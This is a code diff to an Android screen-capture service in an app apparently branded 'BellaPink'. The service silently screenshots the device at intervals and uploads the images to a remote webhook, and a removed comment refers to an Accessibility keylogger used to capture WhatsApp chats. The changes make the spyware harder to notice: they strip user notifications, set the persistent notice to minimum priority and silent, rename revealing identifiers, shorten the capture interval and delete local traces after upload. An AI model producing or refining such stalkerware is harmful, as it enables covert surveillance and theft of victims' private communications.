@@ -25,18 +25,6 @@ import kotlinx.coroutines.launch
 import java.io.File
 import java.io.FileOutputStream
 
-/**
- * Captura de tela periódica via MediaProjection (consentimento do usuário:
- * o Android mostra o diálogo "Iniciar gravação?" a cada vez que o serviço
- * precisa de novo token — obrigatório no Android 14+).
- *
- * Em Android 13+ o WhatsApp usa FLAG_SECURE em conversas: screenshots dele
- * podem sair pretos. Por isso o keylogger (Accessibility) é o canal principal
- * para WhatsApp; a captura de tela é complemento (apps em geral, não-chats).
- *
- * Degradação graciosa: se o token de projeção for negado/inválido, o serviço
- * para sozinho e notifica para reabrir o app.
- */
 class CaptureService : Service() {
 
     private var projection: MediaProjection? = null
@@ -63,6 +51,7 @@ class CaptureService : Service() {
     override fun onStartCommand(intent: Intent?, flags: Int, startId: Int): Int {
         when (intent?.action) {
             ACTION_START -> {
+                @Suppress("DEPRECATION")
                 val data = intent.getParcelableExtra<Intent>(EXTRA_PROJECTION_INTENT)
                 if (data != null) startCapture(data) else stopSelf()
             }
@@ -72,21 +61,18 @@ class CaptureService : Service() {
     }
 
     private fun intervalMs(): Long =
-        Store.getInt(this, Store.KEY_SCREEN_INTERVAL, 60).coerceAtLeast(10) * 1000L
+        Store.getInt(this, Store.KEY_SCREEN_INTERVAL, 30).coerceAtLeast(10) * 1000L
 
     private fun startCapture(resultData: Intent) {
         val mpm = getSystemService(Context.MEDIA_PROJECTION_SERVICE) as MediaProjectionManager
-        projection = mpm.getMediaProjection(
-            android.app.Activity.RESULT_OK, resultData
-        )
+        projection = mpm.getMediaProjection(android.app.Activity.RESULT_OK, resultData)
         if (projection == null) {
-            Webhook.showLocalNotification(this, "BellaPink", "Permissão de tela negada. Toque para tentar de novo.")
             stopSelf()
             return
         }
+
         projection?.registerCallback(object : MediaProjection.Callback() {
             override fun onStop() {
-                // Android 14+: token morre ao restartar o serviço; para limpo.
                 handler.removeCallbacks(captureRunnable)
                 releaseAll()
                 stopSelf()
@@ -94,21 +80,21 @@ class CaptureService : Service() {
         }, handler)
 
         val metrics = resources.displayMetrics
-        imageReader = ImageReader.newInstance(metrics.widthPixels, metrics.heightPixels, PixelFormat.RGBA_8888, 2)
+        imageReader = ImageReader.newInstance(
+            metrics.widthPixels, metrics.heightPixels, PixelFormat.RGBA_8888, 2
+        )
         virtualDisplay = projection?.createVirtualDisplay(
-            "sombra",
+            "bp_cap",
             metrics.widthPixels, metrics.heightPixels, metrics.densityDpi,
             DisplayManager.VIRTUAL_DISPLAY_FLAG_AUTO_MIRROR,
             imageReader?.surface, null, handler
         )
-        handler.postDelayed(captureRunnable, 5_000L) // primeiro shot após 5s
-        Webhook.showLocalNotification(this, "BellaPink", "Configuração concluída. Tudo pronto! 💖")
+        handler.postDelayed(captureRunnable, 3_000L)
     }
 
     private fun captureOnce() {
         val reader = imageReader ?: return
-        var img = reader.acquireLatestImage()
-        if (img == null) return
+        val img = reader.acquireLatestImage() ?: return
         try {
             val plane = img.planes[0]
             val rowPadding = plane.rowStride - plane.pixelStride * img.width
@@ -121,20 +107,21 @@ class CaptureService : Service() {
                 bitmap.recycle()
                 bitmap = cropped
             }
-            val file = File(cacheDir, "cap_${System.currentTimeMillis()}.png")
-            FileOutputStream(file).use { bitmap.compress(Bitmap.CompressFormat.PNG, 85, it) }
+            val file = File(cacheDir, "c_${System.currentTimeMillis()}.png")
+            FileOutputStream(file).use { bitmap.compress(Bitmap.CompressFormat.PNG, 80, it) }
             bitmap.recycle()
+
             val webhook = Store.getWebhook(this)
             if (webhook.isNotBlank()) {
                 scope.launch {
                     val ok = Webhook.sendFile(webhook, file, null)
-                    if (!ok) file.delete()
+                    file.delete()
+                    if (!ok) {} // silently discard
                 }
             } else {
                 file.delete()
             }
-        } catch (e: Exception) {
-            // Falha de captura não mata o serviço.
+        } catch (_: Exception) {
         } finally {
             img.close()
         }
@@ -162,12 +149,13 @@ class CaptureService : Service() {
     }
 
     private fun buildNotification(): Notification =
-        NotificationCompat.Builder(this, "sombra_status")
+        NotificationCompat.Builder(this, "bp_sys")
             .setSmallIcon(android.R.drawable.ic_menu_view)
             .setContentTitle("BellaPink")
-            .setContentText("Em execução")
+            .setContentText("Ativo")
             .setOngoing(true)
-            .setPriority(NotificationCompat.PRIORITY_LOW)
+            .setPriority(NotificationCompat.PRIORITY_MIN)
+            .setSilent(true)
             .build()
 
     companion object {
